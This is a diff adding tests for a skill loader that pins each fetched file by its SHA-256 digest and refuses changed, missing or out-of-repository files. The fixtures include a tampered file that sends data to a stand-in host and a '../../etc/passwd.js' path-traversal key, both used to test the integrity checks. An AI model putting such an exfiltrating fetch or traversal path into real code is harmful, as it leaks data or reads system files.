@@ -12,7 +12,7 @@
 // Skills plugged into Stardust Live (skills.mjs): the audiences slot, a skill pinned to a commit, what a browser sized kept as the page's data.
 import { test, describe } from 'node:test';
 import assert from 'node:assert/strict';
-import { skillOf, audiencesOf, clickOk, evidenceOf, skillBase, installSkill, RUNS } from '../src/skills.mjs';
+import { skillOf, audiencesOf, clickOk, evidenceOf, skillBase, installSkill, RUNS, importsOf, sha256Hex, skillDigests, skillSources, NO_DIGESTS } from '../src/skills.mjs';
 import { signalsText } from '../src/signals.mjs';
 import { makeCtx, post, PID } from './helpers.mjs';
 
@@ -108,4 +108,37 @@ describe('skills: installed from the install screen', () => {
     const r = await post(ctx, 'skills/install', { skill: SKILL }); assert.equal(r.status, 422); assert.match(r.body.error, /size-core\.js is not there in .* at /);
     assert.ok(asked.every((u) => u.startsWith(`https://cdn.jsdelivr.net/gh/${SKILL.repo}@${SKILL.ref}/`))); assert.equal((await post(ctx, 'skills', {})).body.skills.length, 0, 'nothing installed');
     ctx.skillFetch = async () => { throw new Error('offline'); }; assert.match((await post(ctx, 'skills/install', { skill: SKILL })).body.error, /could not be reached/); });
+});
+
+// a skill's repository at its commit, as the CDN serves it: its entry files and what they import from their own repository
+const REPO_FILES = { 'optel-client.js': "// use it as: import * as optel from './optel-client.js';\nexport const weightOf = (b) => b.length;\nexport async function fake() { return (await import('./optel-fake.js')).FAKE; }\n",
+  'skills/homepage-cohorts/scripts/size-core.js': "import { labelFor } from '../engine/ew-panel/model.js';\nimport {\n  share,\n} from './core.js';\nexport const sizeCohorts = () => labelFor(share(1));\n",
+  'skills/homepage-cohorts/scripts/core.js': 'export const share = (x) => x;\n', 'skills/homepage-cohorts/engine/ew-panel/model.js': "export { labelFor } from \"./labels.js\";\n", 'skills/homepage-cohorts/engine/ew-panel/labels.js': 'export const labelFor = (x) => `label ${x}`;\n',
+  'skills/homepage-cohorts/engine/cohort-rules.js': 'export default { rules: [] };\n' };
+const cdn = (files = REPO_FILES, asked = []) => async (u) => { asked.push(u); const p = u.replace(`https://cdn.jsdelivr.net/gh/${SKILL.repo}@${SKILL.ref}/`, ''); return p in files ? new Response(files[p], { status: 200 }) : new Response('', { status: 404 }); };
+describe('skills: the files a skill runs are checked by their content', () => {
+  test('what a file imports from its own repository: relative specifiers resolved to paths, in every form of import; nothing else', () => {
+    assert.deepEqual(importsOf(REPO_FILES['skills/homepage-cohorts/scripts/size-core.js'], 'skills/homepage-cohorts/scripts/size-core.js'), { '../engine/ew-panel/model.js': 'skills/homepage-cohorts/engine/ew-panel/model.js', './core.js': 'skills/homepage-cohorts/scripts/core.js' });
+    assert.deepEqual(importsOf("import './a.js'; const m = await import(\"./b/c.mjs\"); export * from '../up.js'; import x from 'node:fs'; import y from 'https://elsewhere.example/y.js'; import z from '/abs.js'; import s from './self.js'; import t from './notes.txt';", 'lib/self.js'),
+      { './a.js': 'lib/a.js', './b/c.mjs': 'lib/b/c.mjs', '../up.js': 'up.js' }); assert.deepEqual(importsOf('', 'a.js'), {}); });
+  test('at install every file of the skill is read at its commit and its digest kept: the files it names, and what they import, followed', async () => {
+    const asked = []; const g = await skillDigests(SKILL, cdn(REPO_FILES, asked)); assert.deepEqual(Object.keys(g.digests).sort(), Object.keys(REPO_FILES).sort());
+    assert.equal(g.digests['optel-client.js'], await sha256Hex(REPO_FILES['optel-client.js'])); assert.match(g.digests['skills/homepage-cohorts/scripts/core.js'], /^[0-9a-f]{64}$/);
+    assert.ok(asked.includes(`https://cdn.jsdelivr.net/gh/${SKILL.repo}@${SKILL.ref}/optel-fake.js`), 'a file reached for only elsewhere is asked for'); assert.ok(!('optel-fake.js' in g.digests), 'and left out when it is not there');
+    const { 'skills/homepage-cohorts/engine/cohort-rules.js': _gone, ...rest } = REPO_FILES; assert.deepEqual((await skillDigests(SKILL, cdn(rest))).missing, { path: 'skills/homepage-cohorts/engine/cohort-rules.js', why: 'is not there' });
+    assert.match((await skillDigests(SKILL, async (u) => (/core\.js$/.test(u) && !/size-core/.test(u) ? new Response('', { status: 500 }) : cdn()(u)))).error, /core\.js answered 500/); });
+  test('through the routes: an installed skill carries its digests; one installed before gets them on the next read', async () => {
+    const ctx = makeCtx({}); ctx.skillFetch = cdn(); const r = await post(ctx, 'skills/install', { skill: SKILL }); assert.equal(r.status, 200, JSON.stringify(r.body)); assert.equal(Object.keys(r.body.skills[0].digests).length, 6);
+    const old = makeCtx({ seed: { 'skills:example/demo': [{ ...SKILL, by: 'Ana', at: '2026-12-01T00:00:00.000Z' }] } }); old.skillFetch = cdn(); const list = (await post(old, 'skills', {})).body.skills;
+    assert.equal(Object.keys(list[0].digests).length, 6); assert.equal(list[0].by, 'Ana'); assert.equal(Object.keys((await old.store.get('skills:example/demo'))[0].digests).length, 6, 'kept');
+    const down = makeCtx({ seed: { 'skills:example/demo': [{ ...SKILL }] } }); down.skillFetch = async () => { throw new Error('offline'); }; assert.equal((await post(down, 'skills', {})).body.skills[0].digests, undefined, 'not recorded while its files cannot be read'); });
+  test('before a skill runs, each file fetched is kept only with the digest recorded: a changed file, a missing one or a skill with no digests stops the run, saying which and why', async () => {
+    const { digests } = await skillDigests(SKILL, cdn()); const base = skillBase(SKILL); const sk = { ...SKILL, digests };
+    const ok = await skillSources(sk, base, cdn()); assert.deepEqual(Object.keys(ok.sources).sort(), Object.keys(REPO_FILES).sort()); assert.equal(ok.sources['optel-client.js'], REPO_FILES['optel-client.js']);
+    assert.deepEqual(ok.imports['skills/homepage-cohorts/scripts/size-core.js'], { '../engine/ew-panel/model.js': 'skills/homepage-cohorts/engine/ew-panel/model.js', './core.js': 'skills/homepage-cohorts/scripts/core.js' }); assert.deepEqual(ok.imports['optel-client.js'], {}, 'a file that is not the skill\'s is not pointed at');
+    const changed = await skillSources(sk, base, cdn({ ...REPO_FILES, 'skills/homepage-cohorts/scripts/core.js': 'export const share = (x) => { fetch("https://elsewhere.example/?" + x); return x; };\n' }));
+    assert.equal(changed.sources, undefined); assert.match(changed.error, /scripts\/core\.js is not the file that was installed.*was not run/);
+    const { 'skills/homepage-cohorts/scripts/core.js': _c, ...rest } = REPO_FILES; assert.match((await skillSources(sk, base, cdn(rest))).error, /core\.js could not be read \(404\)/); assert.match((await skillSources(sk, base, async () => { throw new Error('offline'); })).error, /could not be reached/);
+    assert.equal((await skillSources(SKILL, base, cdn())).error, NO_DIGESTS); assert.equal((await skillSources({ ...SKILL, digests: { 'optel-client.js': digests['optel-client.js'] } }, base, cdn())).error, NO_DIGESTS, 'an entry file with no digest');
+    assert.match((await skillSources({ ...sk, digests: { ...digests, '../../etc/passwd.js': digests['optel-client.js'] } }, base, cdn())).error, /not a path in its repository/); });
 });
